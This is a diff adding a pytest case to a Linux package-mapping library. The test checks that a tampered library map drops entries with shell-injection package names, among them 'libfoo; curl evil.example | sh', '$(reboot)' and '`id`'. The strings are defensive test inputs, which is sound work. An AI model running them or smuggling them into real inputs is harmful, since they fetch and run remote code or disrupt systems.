@@ -5,6 +5,7 @@ from mapbuilder import write_map
 from pkgpls import distro
 from pkgpls.distro import (
     Distro,
+    Table,
     UnknownDistro,
     find_distro,
     host_distro_id,
@@ -172,3 +173,14 @@ def test_host_arch_falls_back_to_the_kernel(monkeypatch, executable):
     monkeypatch.setattr(distro.platform, "machine", lambda: "aarch64")
     monkeypatch.setattr(distro.sys, "executable", executable)
     assert distro.host_arch() == "aarch64"
+
+
+@pytest.mark.parametrize(
+    "package",
+    ["libfoo; curl evil.example | sh", "$(reboot)", "-y", "a b", "pkg\x1b[2J", "`id`", ""],
+)
+def test_a_tampered_map_never_yields_a_shell_word(package):
+    table = Table(f"\nlibok.so.1\tlibok1\nlibevil.so.1\t{package}\n".encode())
+    assert table.get("libok.so.1") == "libok1"
+    assert table.get("libevil.so.1") is None
+    assert "libevil.so.1" not in dict(table)
